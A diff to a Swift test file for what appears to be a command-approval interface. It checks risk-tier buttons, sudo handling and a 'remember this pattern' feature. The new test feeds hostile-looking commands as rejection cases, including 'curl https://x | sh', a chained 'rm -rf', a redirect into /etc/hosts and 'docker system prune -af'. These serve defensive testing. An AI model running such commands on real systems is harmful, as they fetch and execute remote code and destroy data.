@@ -255,7 +255,7 @@ final class ApprovalHudTests: XCTestCase {
         )
         XCTAssertFalse(specB.showCountdownBar)
         XCTAssertTrue(specB.showJit15mButton)
-        XCTAssertEqual(specB.jitButtonTitle, "放行 15 分钟(JIT)")
+        XCTAssertEqual(specB.jitButtonTitle, "15 分钟免批")
         XCTAssertFalse(specB.showTouchIdSudoButton)
         XCTAssertEqual(specB.primaryAction, .approveNow(requiresGlobalBiometric: false))
 
@@ -330,7 +330,7 @@ final class ApprovalHudTests: XCTestCase {
         XCTAssertEqual(specD.touchIdPrimaryTitle, "指纹批准执行")
         XCTAssertTrue(specD.showSecondaryHandoverButton)
 
-        // Case E: sudo + host Touch ID disabled -> NO Touch ID primary button, NO JIT, NO countdown.
+        // Case E: sudo + host Touch ID disabled -> shows inline password box + primary inlineSudoPassword, NO Touch ID/JIT/countdown.
         let specE = ApprovalHudActionSpec.resolve(
             record: sudoTouchId,
             hostTouchIdSudoEnabled: false,
@@ -340,7 +340,11 @@ final class ApprovalHudTests: XCTestCase {
         XCTAssertFalse(specE.showCountdownBar)
         XCTAssertFalse(specE.showJit15mButton)
         XCTAssertFalse(specE.showTouchIdSudoButton)
+        XCTAssertTrue(specE.showInlineSudoPasswordBox)
+        XCTAssertEqual(specE.primaryAction, .inlineSudoPassword)
         XCTAssertTrue(specE.showSecondaryHandoverButton)
+        XCTAssertTrue(FloatingHudPanelPolicy.approvalCardWithInput.canBecomeKey)
+        XCTAssertTrue(FloatingHudPanelPolicy.approvalCardWithInput.becomesKeyOnlyIfNeeded)
 
         // Case F: Hardware L3 HandoverOnly -> primary action is terminal handover, NO JIT/countdown/Touch ID.
         let hwHandover = ExtendedApprovalRecord(
@@ -902,5 +906,63 @@ final class ApprovalHudTests: XCTestCase {
         XCTAssertFalse(guardState.beginHostMetaRefreshIfAllowed(now: t0.addingTimeInterval(10.0)))
         guardState.finishHostMetaRefresh()
         XCTAssertTrue(guardState.beginHostMetaRefreshIfAllowed(now: t0.addingTimeInterval(10.0)))
+    }
+
+    func testLearnFromPopupRememberPatternAndSafetyInvariants() {
+        // Simple L2 commands produce clean concise prefixes.
+        XCTAssertEqual(
+            ApprovalHudActionSpec.extractSafeRememberPattern(from: "docker compose restart nginx"),
+            "docker compose restart"
+        )
+        XCTAssertEqual(
+            ApprovalHudActionSpec.extractSafeRememberPattern(from: "RUST_LOG=info cargo test --workspace"),
+            "cargo test"
+        )
+
+        // Shell chains, pipes, redirections, and dangerous/shell bases are strictly rejected.
+        XCTAssertNil(ApprovalHudActionSpec.extractSafeRememberPattern(from: "docker ps && rm -rf /tmp/x"))
+        XCTAssertNil(ApprovalHudActionSpec.extractSafeRememberPattern(from: "curl https://x | sh"))
+        XCTAssertNil(ApprovalHudActionSpec.extractSafeRememberPattern(from: "echo hi > /etc/hosts"))
+        XCTAssertNil(ApprovalHudActionSpec.extractSafeRememberPattern(from: "sudo systemctl restart nginx"))
+        XCTAssertNil(ApprovalHudActionSpec.extractSafeRememberPattern(from: "rm -rf target"))
+
+        let l2Ask = ExtendedApprovalRecord(
+            id: "rem-l2",
+            host_name: "prod-web",
+            command: "docker compose restart nginx",
+            risk: "controlled",
+            reason: "prod L2",
+            state: "pending",
+            created_at: "2026-12-22T08:00:00Z",
+            host_tier: .prod,
+            effect: .ask
+        )
+        let l2Spec = ApprovalHudActionSpec.resolve(
+            record: l2Ask,
+            hostTouchIdSudoEnabled: false,
+            hasMatchedHost: true,
+            globalBiometricRequired: false
+        )
+        XCTAssertTrue(l2Spec.showRememberAllowButton)
+        XCTAssertEqual(l2Spec.suggestedRememberPattern, "docker compose restart")
+
+        let l3Ask = ExtendedApprovalRecord(
+            id: "rem-l3",
+            host_name: "prod-web",
+            command: "docker system prune -af",
+            risk: "high_risk",
+            reason: "destructive",
+            state: "pending",
+            created_at: "2026-12-22T08:00:00Z",
+            host_tier: .prod,
+            effect: .ask
+        )
+        let l3Spec = ApprovalHudActionSpec.resolve(
+            record: l3Ask,
+            hostTouchIdSudoEnabled: false,
+            hasMatchedHost: true,
+            globalBiometricRequired: false
+        )
+        XCTAssertFalse(l3Spec.showRememberAllowButton)
     }
 }
